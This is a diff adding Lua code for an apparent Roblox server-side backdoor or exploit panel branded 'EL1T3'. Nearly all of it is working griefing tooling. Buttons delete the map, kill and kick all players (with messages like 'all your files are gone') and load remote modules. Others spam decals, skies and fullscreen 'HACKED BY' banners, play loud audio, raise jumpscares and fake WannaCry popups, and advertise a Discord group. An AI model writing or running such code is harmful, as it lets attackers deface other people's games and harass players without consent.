+					board.Anchored, board.Material, board.Color, board.Parent = true, Enum.Material.Neon, Color3.fromRGB(8, 20, 10), workspace
+					board.CFrame = CFrame.lookAt(board.Position, Vector3.new(spawn.Position.X, board.Position.Y, spawn.Position.Z)) * CFrame.Angles(0, math.pi, 0)
+					local sg = Instance.new("SurfaceGui")
+					sg.Name, sg.Face, sg.SizingMode, sg.PixelsPerStud, sg.Parent = "EL1T3_BillboardGui", Enum.NormalId.Front, Enum.SurfaceGuiSizingMode.PixelsPerStud, 35, board
+					local container = Instance.new("Frame")
+					container.Size, container.BackgroundColor3, container.BorderSizePixel, container.Parent = UDim2.new(1, 0, 1, 0), Color3.fromRGB(6, 14, 8), 0, sg
+					local mainTxt = Instance.new("TextLabel")
+					mainTxt.Name, mainTxt.Size, mainTxt.Position, mainTxt.BackgroundTransparency = "BillboardMainText", UDim2.new(1, -24, 0.44, 0), UDim2.new(0, 12, 0.08, 0), 1
+					mainTxt.Text, mainTxt.TextColor3, mainTxt.TextStrokeColor3, mainTxt.TextStrokeTransparency = DEFAULT_SPAM_MSG, Color3.fromRGB(0, 255, 65), Color3.fromRGB(0, 0, 0), 0
+					mainTxt.Font, mainTxt.TextScaled, mainTxt.Parent = Enum.Font.FredokaOne, true, container
+					local discLbl = Instance.new("TextLabel")
+					discLbl.Name, discLbl.Size, discLbl.Position = "DiscordLinkLabel", UDim2.new(0.88, 0, 0.28, 0), UDim2.new(0.06, 0, 0.56, 0)
+					discLbl.BackgroundColor3, discLbl.Text, discLbl.TextColor3 = Color3.fromRGB(12, 42, 18), DISCORD_LINK, Color3.fromRGB(90, 255, 130)
+					discLbl.TextStrokeColor3, discLbl.TextStrokeTransparency, discLbl.Font, discLbl.TextScaled = Color3.fromRGB(0, 0, 0), 0, Enum.Font.Code, true
+					discLbl.Parent = container; safeCorner(discLbl, UDim.new(0, 8))
+					local miniCubesFolder = Instance.new("Folder"); miniCubesFolder.Name, miniCubesFolder.Parent = "EL1T3_Mini_1X_Cubes", workspace
+					local topY, floatingEntries, idx = base.Position.Y + (base.Size.Y * 0.5), {}, 0
+					for gx = -120, 120, 15 do
+						for gz = -120, 120, 15 do
+							idx += 1
+							local miniCube = Instance.new("Part")
+							miniCube.Name, miniCube.Size = "EL1T3_LightGreen_Neon_Cube_" .. idx, Vector3.new(3.5, 3.5, 3.5)
+							local startPos = Vector3.new(gx, topY + 8 + ((idx * 5) % 24), gz)
+							miniCube.Position, miniCube.Anchored, miniCube.CanCollide = startPos, true, false
+							miniCube.Material, miniCube.Color, miniCube.Parent = Enum.Material.Neon, Color3.fromRGB(95, 255, 125), miniCubesFolder
+							for _, face in ipairs(Enum.NormalId:GetEnumItems()) do
+								local d = Instance.new("Decal")
+								d.Name, d.Texture, d.Face, d.Parent = "EL1T3_1X_FaceDecal_" .. face.Name, normalizeAssetId(DECAL_ID) or DECAL_ID, face, miniCube
+							end
+							table.insert(floatingEntries, { part = miniCube, basePos = startPos, phase = idx * 0.47, amp = 1.4 + (idx % 4) * 0.45, spd = 1.6 + (idx % 5) * 0.25 })
+						end
+					end
+					local t0 = os.clock()
+					levitateConn = RunService.Heartbeat:Connect(function()
+						if not miniCubesFolder.Parent then
+							if levitateConn then levitateConn:Disconnect(); levitateConn = nil end
+							return
+						end
+						local elapsed = os.clock() - t0
+						for _, item in ipairs(floatingEntries) do
+							if item.part and item.part.Parent then
+								local yLift = math.sin(elapsed * item.spd + item.phase) * item.amp
+								item.part.CFrame = CFrame.new(item.basePos + Vector3.new(0, yLift, 0)) * CFrame.Angles(math.cos(elapsed * 0.7 + item.phase) * 0.25, elapsed * 0.9 + item.phase, 0)
+							end
+						end
+					end)
+				end)
+			end
+
+			addSectionHeader(page, "[ HUB & RIG ]", y); y += 28
+			addActionRow(page, "Habby Hub SS", y, function()
+				runHabbyHubForInvoker(contextPlayer, function()
+					setGuiOpen(true)
+					if pages["Credits"] then for _, p in pairs(pages) do p.Visible = false end; pages["Credits"].Visible = true end
+				end)
+			end); y += 38
+			addActionRow(page, "Epic Backdoor SS Executor", y, function()
+				runEpicBackdoorExecutor(function()
+					setGuiOpen(true)
+					if pages["Serverside"] then for _, p in pairs(pages) do p.Visible = false end; pages["Serverside"].Visible = true end
+				end)
+			end); y += 38
+			addActionRow(page, "EL1T3 Hub", y, function()
+				setGuiOpen(true)
+				if pages["Credits"] then for _, p in pairs(pages) do p.Visible = false end; pages["Credits"].Visible = true end
+			end); y += 38
+			addActionRow(page, "R6", y, function() switchPlayerToR6(contextPlayer or player or findInvokerPlayer()) end); y += 44
+
+			addSectionHeader(page, "[ SKY & DECAL SPAM ]", y); y += 28
+			addActionRow(page, "1x1x1x1 Sky", y, function() applySky(DECAL_ID, "EL1T3_1x1x1x1_Sky") end); y += 38
+			addActionRow(page, "Old 1x1x1x1 Sky", y, function() applySky(OLD_1X_LEGACY_ID, "EL1T3_Old_1x1x1x1_Sky", OLD_1X_DECAL_ID) end); y += 38
+			addActionRow(page, "Old 1x1x1x1 Decal Spam", y, function() spamDecals(OLD_1X_LEGACY_ID, "EL1T3_OLD_1X_DECAL", OLD_1X_DECAL_ID) end); y += 38
+			addActionRow(page, "Particle Spammer", y, function() spamParticles(PARTICLE_ID) end); y += 38
+			addActionRow(page, "Decal Spammer # loud audio with banner message", y, function()
+				applySky(DECAL_ID, "EL1T3_1x1x1x1_Sky"); playSsMusic("rbxassetid://104181508980428", 10, 0.2); spamDecals(DECAL_ID, "EL1T3_SPAM_DECAL")
+				for _, c in ipairs(getBroadcastGuis()) do
+					pcall(function()
+						local old = c:FindFirstChild("EL1T3_TOP_BANNER"); if old then old:Destroy() end
+						local sg = Instance.new("ScreenGui"); sg.Name, sg.DisplayOrder, sg.ResetOnSpawn, sg.IgnoreGuiInset, sg.Parent = "EL1T3_TOP_BANNER", 450, false, true, c
+						local bar = Instance.new("Frame"); bar.Size, bar.Position, bar.BackgroundColor3, bar.BackgroundTransparency, bar.Parent = UDim2.new(1, 0, 0, 56), UDim2.new(0, 0, 0, 34), Color3.fromRGB(10, 12, 10), 0.22, sg
+						local lbl = Instance.new("TextLabel"); lbl.Size, lbl.BackgroundTransparency, lbl.Text = UDim2.new(1, -24, 1, -6), 1, "Join EL1T3 GROUP NOW HACKED BY 1X1X1X1"
+						lbl.TextColor3, lbl.TextStrokeColor3, lbl.TextStrokeTransparency, lbl.Font, lbl.TextScaled, lbl.Parent = Color3.fromRGB(0, 220, 40), Color3.fromRGB(0, 0, 0), 0, Enum.Font.FredokaOne, true, bar
+					end)
+				end
+			end); y += 38
+			addActionRow(page, "TEAM EL1T3 Sky", y, function() applySky(TEAM_EL1T3_DECAL_ID, "TEAM_EL1T3_Sky") end); y += 38
+			addActionRow(page, "TEAM EL1T3 Decal Spam", y, function() spamDecals(TEAM_EL1T3_DECAL_ID, "EL1T3_TEAM_DECAL") end); y += 38
+			addActionRow(page, "Allahu Akbar Sky", y, function() applySky(ALLAHU_AKBAR_DECAL_ID, "EL1T3_AllahuAkbar_Sky") end); y += 38
+			addActionRow(page, "Allahu Akbar Decal Spam", y, function() spamDecals(ALLAHU_AKBAR_DECAL_ID, "EL1T3_ALLAHU_DECAL") end); y += 38
+			addActionRow(page, "Allahu Akbar Sky + Decal Spam + Music", y, function()
+				applySky(ALLAHU_AKBAR_DECAL_ID, "EL1T3_AllahuAkbar_Sky"); spamDecals(ALLAHU_AKBAR_DECAL_ID, "EL1T3_ALLAHU_DECAL"); playSsMusic(ALLAHU_AKBAR_AUDIO_ID, 10, 1.8)
+			end); y += 38
+			addActionRow(page, "Hallelujah Sky", y, function() applySky(HALLELUJAH_DECAL_ID, "EL1T3_Hallelujah_Sky") end); y += 38
+			addActionRow(page, "Hallelujah Decal Spam", y, function() spamDecals(HALLELUJAH_DECAL_ID, "EL1T3_HALLELUJAH_DECAL") end); y += 38
+			addActionRow(page, "Hallelujah Sky + Decal Spam + Music", y, function()
+				applySky(HALLELUJAH_DECAL_ID, "EL1T3_Hallelujah_Sky"); spamDecals(HALLELUJAH_DECAL_ID, "EL1T3_HALLELUJAH_DECAL"); playSsMusic(HALLELUJAH_AUDIO_ID, 10, 1.8)
+			end); y += 44
+
+			addSectionHeader(page, "[ AUDIO & MUSIC ]", y); y += 28
+			for _, tr in ipairs({
+				{"Music: Spooky Scary Skeletons", "rbxassetid://104181508980428", 10, 0.2},
+				{"Music: It's Raining Tacos", "rbxassetid://142376088", 10, 0.6},
+				{"Audio: Your scripts is nothing compare to mine", YOUR_SCRIPTS_AUDIO_ID, 10, 1},
+				{"Audio: This server will burn there is no hope haha", SERVER_BURN_AUDIO_ID, 10, 1},
+				{"Audio: you said im fake but i show u im real", REAL_AUDIO_ID, 10, 1},
+				{"Mango Phonk (Vol 10, Speed 0.2)", MANGO_PHONK_ID, 10, 0.2},
+				{"Phonk #1 (Vol 10)", PHONK_1_ID, 10, 1},
+				{"Phonk #2 (Vol 10)", PHONK_2_ID, 10, 1},
+				{"Phonk #3 (Vol 10)", PHONK_3_ID, 10, 1},
+				{"Cry For Me (Vol 10)", CRY_FOR_ME_ID, 10, 1},
+				{"Laurent Lombard – Jumpstyle (Vol 10)", JUMPSTYLE_AUDIO_ID, 10, 1},
+				{"Allahu Akbar Kabira (Vol 10, Speed 1.8)", ALLAHU_AKBAR_AUDIO_ID, 10, 1.8},
+				{"Hallelujah (Vol 10, Speed 1.8)", HALLELUJAH_AUDIO_ID, 10, 1.8}
+			}) do
+				addActionRow(page, tr[1], y, function() playSsMusic(tr[2], tr[3], tr[4]) end); y += 38
+			end
+
+			local _, applyDistortUi = addToggleRow(page, "Distort (Brutal Boost)", y, false, function(on)
+				distortMode = on and "heavy" or (distortMode == "heavy" and "none" or distortMode)
+				if on and setDistortX2Ui then setDistortX2Ui(false) end
+				refreshAllActiveSoundsDistortion()
+			end)
+			setDistortUi = applyDistortUi; y += 38
+
+			local _, applyDistortX2Ui = addToggleRow(page, "Distort x2 (Safe Boost)", y, false, function(on)
+				distortMode = on and "x2" or (distortMode == "x2" and "none" or distortMode)
+				if on and setDistortUi then setDistortUi(false) end
+				refreshAllActiveSoundsDistortion()
+			end)
+			setDistortX2Ui = applyDistortX2Ui; y += 38
+
+			addActionRow(page, "Stop Music", y, stopSsMusic); y += 44
+
+			addSectionHeader(page, "[ MORPHS ]", y); y += 28
+			for _, m in ipairs({
+				{"goner", 4513235536, "G"}, {"Mimic", 77842202241216, "load"}, {"John Doe", 80147538511861, "john"},
+				{"Void Boss", 3306802406, "Player"}, {"Guest 666", 5984643716, "load"}, {"Fredbear", 77592635370325, "fredballs"},
+				{"Xester V2", 6099241563, "load"}, {"Chronos Sentinel", 4661847142, "load"}, {"Void Purge", 77842202241216, "load"},
+				{"Organator", 119819780800418, "MorphMonster", "organator"}, {"Guilt", 75834950186546, "MorphMonster", "guilt"},
+				{"Locust", 75834950186546, "MorphMonster", "locust"}, {"Middle Finger Hand", 5375399205, "Player"},
+				{"Verity", 122006297415658, "load"}
+			}) do
+				addActionRow(page, m[1], y, function() runModule(m[2], getInvokerName(contextPlayer), m[3], m[4]) end); y += 38
+			end
+			y += 6
+
+			addSectionHeader(page, "[ SERVER CONTROL ]", y); y += 28
+			addActionRow(page, "HD Admin", y, function()
+				runHdAdminForInvoker(contextPlayer or player or findInvokerPlayer(), function()
+					setGuiOpen(true)
+					if pages["Serverside"] then for _, p in pairs(pages) do p.Visible = false end; pages["Serverside"].Visible = true end
+				end)
+			end); y += 38
+			addActionRow(page, "Chat All", y, toggleChatAll); y += 38
+			addActionRow(page, "Control teams", y, toggleInfiniteTeamControl); y += 38
+			addActionRow(page, "Give F3X Tools", y, function() runModule(F3X_MODULE_ID, getInvokerName(contextPlayer or player or findInvokerPlayer()), "F3X") end); y += 38
+			addActionRow(page, "Ban Hammer", y, function() runModule(BAN_HAMMER_MODULE_ID, getInvokerName(contextPlayer or player or findInvokerPlayer()), "Hammer", "BanHammer") end); y += 38
+			addActionRow(page, "Unanchor All Parts", y, function() setWorkspacePartsAction("unanchor") end); y += 38
+			addActionRow(page, "Anchor All Parts", y, function() setWorkspacePartsAction("anchor") end); y += 38
+			addActionRow(page, "Break Joints All", y, function() setWorkspacePartsAction("break") end); y += 38
+			addActionRow(page, "Clear Workspace Parts", y, function() setWorkspacePartsAction("clear") end); y += 38
+			addActionRow(page, "Stop All Sounds", y, stopAllServerSounds); y += 38
+			addActionRow(page, "Respawn All Players", y, respawnAllPlayersNow); y += 38
+			addActionRow(page, "Low Gravity (Server)", y, function() pcall(function() workspace.Gravity = 45 end) end); y += 38
+			addActionRow(page, "Normal Gravity (Server)", y, function() pcall(function() workspace.Gravity = 196.2 end) end); y += 38
+			addActionRow(page, "Midnight Time", y, function() pcall(function() Lighting.ClockTime = 0 end) end); y += 38
+			addActionRow(page, "Day Time", y, function() pcall(function() Lighting.ClockTime = 14 end) end); y += 38
+			addActionRow(page, "Fog / Darkness", y, function() setDarkFogEnabled(true) end); y += 38
+			addActionRow(page, "Clear Fog", y, function() setDarkFogEnabled(false) end); y += 38
+
+			local function triggerServerJumpscare()
+				local imgId = normalizeAssetId(JUMPSCARE_DECAL_ID) or JUMPSCARE_DECAL_ID
+				local sndId = normalizeAssetId(JUMPSCARE_AUDIO_ID) or JUMPSCARE_AUDIO_ID
+				for _, c in ipairs(getBroadcastGuis()) do
+					pcall(function()
+						local old = c:FindFirstChild("EL1T3_SERVER_JUMPSCARE")
+						if old then old:Destroy() end
+						local sg = Instance.new("ScreenGui")
+						sg.Name, sg.DisplayOrder, sg.ResetOnSpawn, sg.IgnoreGuiInset, sg.Parent = "EL1T3_SERVER_JUMPSCARE", 700, false, true, c
+						local img = Instance.new("ImageLabel")
+						img.Name, img.Size, img.Position, img.Rotation = "JumpscareImage", UDim2.new(1, 0, 1, 0), UDim2.new(0, 0, 0, 0), 0
+						img.BackgroundColor3, img.BackgroundTransparency, img.BorderSizePixel = Color3.fromRGB(0, 0, 0), 0, 0
+						img.Image, img.ImageTransparency, img.ScaleType, img.ZIndex, img.Parent = imgId, 0, Enum.ScaleType.Stretch, 50, sg
+						local snd = Instance.new("Sound")
+						snd.Name, snd.SoundId, snd.Volume, snd.Looped, snd.Parent = "EL1T3_JumpscareAudio", sndId, 10, false, sg
+						local done = false
+						local function cleanup()
+							if done then return end
+							done = true
+							pcall(function() snd:Stop() end)
+							if sg and sg.Parent then sg:Destroy() end
+						end
+						snd.Ended:Connect(cleanup)
+						snd:Play()
+						task.spawn(function()
+							local t0, started = os.clock(), false
+							while sg.Parent and not done do
+								local dt = os.clock() - t0
+								if snd.IsPlaying then started = true
+								elseif started and snd.TimeLength > 0 and snd.TimePosition >= (snd.TimeLength - 0.05) then cleanup(); break
+								elseif dt > 4.0 and not started then cleanup(); break
+								elseif dt > 30.0 then cleanup(); break end
+								task.wait(0.1)
+							end
+						end)
+					end)
+				end
+			end
+
+			addActionRow(page, "Jumpscare", y, triggerServerJumpscare); y += 38
+			addActionRow(page, "Void Purge (Deletes all GUI)", y, function()
+				voidPurgeActive = true
+				voidPurgeToken += 1
+				local tok = voidPurgeToken
+				local chosenSky = VOID_PURGE_SKIES[math.random(1, #VOID_PURGE_SKIES)]
+				applySky(chosenSky.tex, chosenSky.name, chosenSky.fallback)
+				spamDecals(chosenSky.tex, "EL1T3_VOIDPURGE_DECAL", chosenSky.fallback)
+				showStaticGreenHint()
+				local chosenPhonk = VOID_PURGE_PHONKS[math.random(1, #VOID_PURGE_PHONKS)]
+				local normAudio = normalizeAssetId(chosenPhonk) or chosenPhonk
+				playSsMusic(normAudio, 10, 1)
+				local function attachLoopSound(parent, name)
+					if not parent then return end
+					pcall(function()
+						local old = parent:FindFirstChild(name); if old then old:Destroy() end
+						local s = Instance.new("Sound")
+						s.Name, s.SoundId, s.Volume, s.PlaybackSpeed, s.Looped, s.RollOffMode, s.Parent = name, normAudio, 10, 1, true, Enum.RollOffMode.Linear, parent
+						s:Play()
+					end)
+				end
+				attachLoopSound(SoundService, "EL1T3_VOIDPURGE_MUSIC")
+				attachLoopSound(workspace, "EL1T3_VOIDPURGE_MUSIC")
+				for _, plr in ipairs(Players:GetPlayers()) do
+					local pg = plr:FindFirstChildOfClass("PlayerGui")
+					if pg then attachLoopSound(pg, "EL1T3_VOIDPURGE_MUSIC") end
+					local hrp = plr.Character and (plr.Character:FindFirstChild("HumanoidRootPart") or plr.Character:FindFirstChild("Head"))
+					if hrp then attachLoopSound(hrp, "EL1T3_VOIDPURGE_MUSIC") end
+				end
+				clearWorkspaceMapKeepPlayers()
+				local function cleanConflictingGuiContainer(container)
+					if not container then return end
+					pcall(function()
+						for _, child in ipairs(container:GetChildren()) do
+							if child:IsA("ScreenGui") then
+								if child.Name == "EL1T3_STATIC_HINT_BAR" then
+									-- keep hint
+								elseif child.Name == "EL1T3_GUI" or child.Name == "EL1T3_TOGGLE_GUI" or child.Name == "EL1T3_FLY_GUI" or child.Name == "EL1T3_TOUCH_FLING" or child.Name == "EL1T3_FULLSCREEN_SPAM" or child.Name == "EL1T3_SERVER_JUMPSCARE" then
+									child:Destroy()
+								else
+									local lower = child.Name:lower()
+									if lower:find("ss", 1, true) or lower:find("backdoor", 1, true) or lower:find("executor", 1, true) or lower:find("serverside", 1, true) or lower:find("hub", 1, true) then
+										child:Destroy()
+									end
+								end
+							end
+						end
+					end)
+				end
+				for _, plr in ipairs(Players:GetPlayers()) do cleanConflictingGuiContainer(plr:FindFirstChildOfClass("PlayerGui")) end
+				if IS_SERVER then pcall(function() cleanConflictingGuiContainer(game:GetService("StarterGui")) end) end
+				destroyEntireEl1t3GuiSystem(contextRoot)
+				task.delay(0.15, function()
+					if not voidPurgeActive or voidPurgeToken ~= tok then return end
+					showStaticGreenHint()
+					attachLoopSound(SoundService, "EL1T3_VOIDPURGE_MUSIC")
+					attachLoopSound(workspace, "EL1T3_VOIDPURGE_MUSIC")
+					for _, plr in ipairs(Players:GetPlayers()) do
+						local pg = plr:FindFirstChildOfClass("PlayerGui")
+						if pg then attachLoopSound(pg, "EL1T3_VOIDPURGE_MUSIC") end
+					end
+				end)
+				startVoidDeathLoop(tok)
+			end); y += 38
+			addActionRow(page, "Server Destruction (Deletes all GUI)", y, function()
+				clearWorkspaceMapKeepPlayers(); applySky(DECAL_ID, "EL1T3_Destruction_Sky"); buildDestructionSpawnAndBanner()
+				spamDecals(DECAL_ID, "EL1T3_DESTRUCTION_DECAL"); playSsMusic(CRY_FOR_ME_ID, 10, 1); destroyEntireEl1t3GuiSystem(contextRoot)
+			end); y += 38
+			addActionRow(page, "Shutdown (Kick all)", y, function() executeContextKick(contextPlayer, "all your files are gone", "all your files are gone") end); y += 38
+			addActionRow(page, serverContextNow and "Kill all" or "Kill self", y, function()
+				if isRunningOnServerContext(contextPlayer) then killAllPlayersNow() else local _, h = getCharacter(contextPlayer); if h then h.Health = 0 end end
+			end); y += 38
+			addActionRow(page, serverContextNow and "Kick all" or "Kick self", y, function() executeContextKick(contextPlayer, "Kicked by EL1T3 TEAM.", "Kicked by EL1T3 TEAM.") end); y += 38
+			addActionRow(page, serverContextNow and "Error 1001 (Kick all)" or "Error 1001 (Kick self)", y, function() executeContextKick(contextPlayer, ERROR_1001_MSG, ERROR_1001_MSG) end); y += 38
+			addActionRow(page, serverContextNow and "Error Code 267 (Kick all)" or "Error Code 267 (Kick self)", y, function() executeContextKick(contextPlayer, ERROR_267_MSG, ERROR_267_MSG) end); y += 44
+
+			addSectionHeader(page, "[ MESSAGES & SPAM ]", y); y += 28
+			addActionRow(page, "1X1X1X1 HINT MESSAGE", y, runHintSequence); y += 38
+			addActionRow(page, "STATIC HINT: This Server is fucked by EL1T3 TEAM", y, showStaticGreenHint); y += 38
+
+			local function broadcastServerSpam()
+				local finalMsg = DEFAULT_SPAM_MSG
+				for _, c in ipairs(getBroadcastGuis()) do
+					pcall(function()
+						local sg = c:FindFirstChild("EL1T3_FULLSCREEN_SPAM")
+						if not sg then
+							sg = Instance.new("ScreenGui"); sg.Name, sg.DisplayOrder, sg.ResetOnSpawn, sg.IgnoreGuiInset, sg.Parent = "EL1T3_FULLSCREEN_SPAM", 400, false, true, c
+							local bg = Instance.new("Frame"); bg.Name, bg.Size, bg.Position = "SpamBackdrop", UDim2.new(1, 0, 1, 0), UDim2.new(0, 0, 0, 0)
+							bg.BackgroundColor3, bg.BackgroundTransparency, bg.BorderSizePixel, bg.ZIndex, bg.Parent = Color3.fromRGB(0, 0, 0), 0.25, 0, 1, sg
+							local lbl = Instance.new("TextLabel"); lbl.Name, lbl.AnchorPoint, lbl.Size, lbl.Position = "SpamMainText", Vector2.new(0.5, 0.5), UDim2.new(0.96, 0, 0.48, 0), UDim2.new(0.5, 0, 0.5, 0)
+							lbl.BackgroundTransparency, lbl.Text = 1, finalMsg
+							lbl.TextColor3, lbl.TextStrokeColor3, lbl.TextStrokeTransparency = Color3.fromRGB(0, 255, 65), Color3.fromRGB(0, 0, 0), 0
+							lbl.Font, lbl.TextScaled, lbl.TextWrapped, lbl.ZIndex, lbl.Parent = Enum.Font.FredokaOne, true, true, 2, bg
+							local dec = Instance.new("ImageLabel"); dec.Name, dec.AnchorPoint, dec.Size, dec.Position = "AnimatedSpamDecal", Vector2.new(0.5, 0.5), UDim2.new(0, 240, 0, 240), UDim2.new(0.5, 0, 0.5, 0)
+							dec.BackgroundTransparency, dec.Image, dec.ImageTransparency, dec.ZIndex, dec.Parent = 1, normalizeAssetId(DECAL_ID) or DECAL_ID, 0, 6, bg
+							local tSpam, spConn = os.clock()
+							spConn = RunService.Heartbeat:Connect(function()
+								if not (sg.Parent and sg:GetAttribute("SpamAlive") == true and lbl.Parent and dec.Parent) then
+									if spConn then spConn:Disconnect() end; return
+								end
+								local p = os.clock() - tSpam
+								if lbl.Text ~= finalMsg then lbl.Text = finalMsg end
+								local decPulse = 1 + math.sin(p * 6.5) * 0.28
+								dec.Size = UDim2.new(0, 240 * decPulse, 0, 240 * decPulse)
+								dec.Position = UDim2.new(0.5 + math.cos(p * 3.4) * 0.24, 0, 0.5 + math.sin(p * 4.8) * 0.16, 0)
+								dec.Rotation = math.sin(p * 5.2) * 38
+								lbl.Size = UDim2.new(0.94 + math.sin(p * 4.2) * 0.04, 0, 0.46 + math.cos(p * 5.0) * 0.09, 0)
+								lbl.Position = UDim2.new(0.5 + math.sin(p * 3.6) * 0.045, 0, 0.5 + math.cos(p * 4.6) * 0.075, 0)
+								lbl.Rotation = math.sin(p * 4.0) * 16
+							end)
+						end
+						sg:SetAttribute("SpamAlive", true); sg:SetAttribute("SpamText", finalMsg)
+						local mainLbl = sg:FindFirstChild("SpamMainText", true)
+						if mainLbl and mainLbl:IsA("TextLabel") then mainLbl.Text = finalMsg end
+					end)
+				end
+			end
+
+			clearSpam = function()
+				for _, c in ipairs(getBroadcastGuis()) do
+					pcall(function() for _, ch in ipairs(c:GetChildren()) do if ch.Name == "EL1T3_FULLSCREEN_SPAM" then ch:SetAttribute("SpamAlive", false); ch:Destroy() end end end)
+				end
+			end
+
+			syncLiveSpamLabels = function() if spamActive then broadcastServerSpam() end end
+			emitSpam = function() broadcastServerSpam() end
+
+			local function startSpamLoop(on)
+				spamActive, spamTok = (on == true), spamTok + 1
+				local cur = spamTok
+				if setSpamToggleUi then setSpamToggleUi(spamActive) end
+				if spamActive then
+					broadcastServerSpam()
+					task.spawn(function()
+						while spamActive and spamTok == cur do
+							task.wait(0.35)
+							if not spamActive or spamTok ~= cur then break end
+							syncLiveSpamLabels()
+						end
+					end)
+				else
+					clearSpam()
+				end
+			end
+
+			toggleSpamStateServer = startSpamLoop
+			applySpamTextServer = function() startSpamLoop(true) end
+			clearSpamStateServer = function()
+				spamActive, spamTok = false, spamTok + 1
+				if setSpamToggleUi then setSpamToggleUi(false) end
+				clearSpam()
+			end
+
+			local spamToggleBtn, applySpamToggleUi = addToggleRow(page, "Spam message", y, false, toggleSpamStateServer, "SetSpamActive")
+			spamToggleBtn.Name, setSpamToggleUi = "EL1T3_SpamToggleBtn", applySpamToggleUi; y += 38
+
+			local applySpamBtn = addActionRow(page, "Apply / Send Spam Text", y, applySpamTextServer, "ApplySpam")
+			applySpamBtn.Name = "EL1T3_ApplySpamBtn"; y += 38
+
+			local clearSpamBtn = addActionRow(page, "Clear spam message", y, clearSpamStateServer, "ClearSpam")
+			clearSpamBtn.Name = "EL1T3_ClearSpamBtn"; y += 44
+
+			if IS_SERVER and syncRemote then
+				tryAttachLocalScript(screenGui, "EL1T3_SpamBridge", [[
+					local Players = game:GetService("Players")
+					local root = script.Parent
+					local syncRemote = root:FindFirstChild("EL1T3_GUI_SYNC")
+					if not syncRemote and Players.LocalPlayer then
+						local pg = Players.LocalPlayer:FindFirstChildOfClass("PlayerGui")
+						if pg then syncRemote = pg:FindFirstChild("EL1T3_GUI_SYNC", true) end
+					end
+					if not syncRemote then return end
+					local function findByName(name) for _, d in ipairs(root:GetDescendants()) do if d.Name == name then return d end end end
+					local toggleBtn, applyBtn, clearBtn = findByName("EL1T3_SpamToggleBtn"), findByName("EL1T3_ApplySpamBtn"), findByName("EL1T3_ClearSpamBtn")
+					local active = false
+					local function setUi(val)
+						active = (val == true)
+						if toggleBtn then
+							toggleBtn.Text = active and "On" or "Off"
+							toggleBtn.BackgroundColor3 = active and Color3.fromRGB(0, 170, 45) or Color3.fromRGB(12, 55, 18)
+						end
+					end
+					if toggleBtn then
+						toggleBtn.MouseButton1Click:Connect(function()
+							local nextVal = not active; setUi(nextVal)
+							pcall(function() syncRemote:FireServer("SetSpamActive", nextVal) end)
+						end)
+					end
+					if applyBtn then
+						applyBtn.MouseButton1Click:Connect(function()
+							setUi(true)
+							pcall(function() syncRemote:FireServer("ApplySpam") end)
+						end)
+					end
+					if clearBtn then
+						clearBtn.MouseButton1Click:Connect(function()
+							setUi(false)
+							pcall(function() syncRemote:FireServer("ClearSpam") end)
+						end)
+					end
+				]])
+			end
+
+			addSectionHeader(page, "[ POP UPS ]", y); y += 28
+			addActionRow(page, "WannaCry", y, function()
+				triggerWannaCryPopups(contextPlayer)
+			end); y += 38
+			addActionRow(page, "Idiot Pop ups", y, function()
+				triggerIdiotPopups(contextPlayer)
+			end); y += 38
+			addActionRow(page, "EL1T3 Pop ups", y, function()
+				triggerEl1t3Popups(contextPlayer)
+			end); y += 44
+
+			addSectionHeader(page, "[ CLEANERS ]", y); y += 28
+			addActionRow(page, "Chat Cleaner", y, cleanChatSpam); y += 38
+			addActionRow(page, "Hint Cleaner", y, clearAllHints); y += 38
+			addActionRow(page, "Teams Cleaner", y, cleanSpamTeams); y += 38
+			addActionRow(page, "Pop ups cleaner", y, function()
+				cleanWannaCryPopups(contextPlayer)
+				cleanIdiotPopups(contextPlayer)
+				cleanEl1t3Popups(contextPlayer)
+			end); y += 38
+			addActionRow(page, "Decal Cleaner", y, function()
+				hintToken += 1; clearAnimatedHints()
+				pcall(function()
+					for _, o in ipairs(workspace:GetDescendants()) do
+						if o:IsA("Decal") and (o.Texture == DECAL_ID or isOld1xTexture(o.Texture) or o.Texture == TEAM_EL1T3_DECAL_ID or o.Texture == ALLAHU_AKBAR_DECAL_ID or o.Texture == HALLELUJAH_DECAL_ID) then o:Destroy() end
+					end
+					for _, c in ipairs(getBroadcastGuis()) do local b = c:FindFirstChild("EL1T3_TOP_BANNER"); if b then b:Destroy() end end
+				end)
+			end); y += 38
+			addActionRow(page, "Particle Cleaner", y, cleanSpamParticles); y += 38
+			addActionRow(page, "Sky Cleaner", y, function() pcall(function() for _, v in ipairs(Lighting:GetChildren()) do if v:IsA("Sky") then v:Destroy() end end end) end); y += 44
+
+			addSectionHeader(page, "[ 1X1X1X1 ]", y); y += 28
+			addActionRow(page, "1x1x1x1 Sky", y, function() applySky(DECAL_ID, "EL1T3_1x1x1x1_Sky") end); y += 38
+			addActionRow(page, "1x1x1x1 Decal Spam", y, function() spamDecals(DECAL_ID, "EL1T3_1X1X1X1_DECAL") end); y += 38
+			addActionRow(page, "1X1X1X1 HINT MESSAGE", y, runHintSequence); y += 44
+
+			local CALL_RING_ASSET_ID = "rbxassetid://99884443821413"
+			local CALL_PICKUP_ASSET_ID = "rbxassetid://2618158728"
+
+			local function triggerCallSequence()
+				for _, c in ipairs(getBroadcastGuis()) do
+					pcall(function()
+						local existing = c:FindFirstChild("EL1T3_1X_CALL_GUI")
+						if existing then existing:Destroy() end
+						local sg = Instance.new("ScreenGui")
+						sg.Name, sg.DisplayOrder, sg.ResetOnSpawn, sg.IgnoreGuiInset, sg.Parent = "EL1T3_1X_CALL_GUI", 600, false, true, c
+						local ringSound = Instance.new("Sound")
+						ringSound.Name, ringSound.SoundId, ringSound.Volume, ringSound.Looped, ringSound.Parent = "EL1T3_CallRingSound", normalizeAssetId(CALL_RING_ASSET_ID) or CALL_RING_ASSET_ID, 10, true, sg
+						ringSound:Play()
+						local card = Instance.new("Frame")
+						card.Name, card.AnchorPoint, card.Position, card.Size = "CallCard", Vector2.new(0.5, 0.5), UDim2.new(0.5, 0, 0.5, 0), UDim2.new(0, 270, 0, 340)
+						card.BackgroundColor3, card.BorderSizePixel, card.ZIndex, card.Parent = Color3.fromRGB(22, 22, 24), 0, 10, sg
+						safeCorner(card, UDim.new(0, 12)); safeStroke(card, Color3.fromRGB(0, 255, 65), 2)
+						local avatarHolder = Instance.new("Frame")
+						avatarHolder.AnchorPoint, avatarHolder.Position, avatarHolder.Size = Vector2.new(0.5, 0), UDim2.new(0.5, 0, 0, 24), UDim2.new(0, 108, 0, 108)
+						avatarHolder.BackgroundColor3, avatarHolder.BorderSizePixel, avatarHolder.ClipsDescendants, avatarHolder.ZIndex, avatarHolder.Parent = Color3.fromRGB(38, 38, 42), 0, true, 11, card
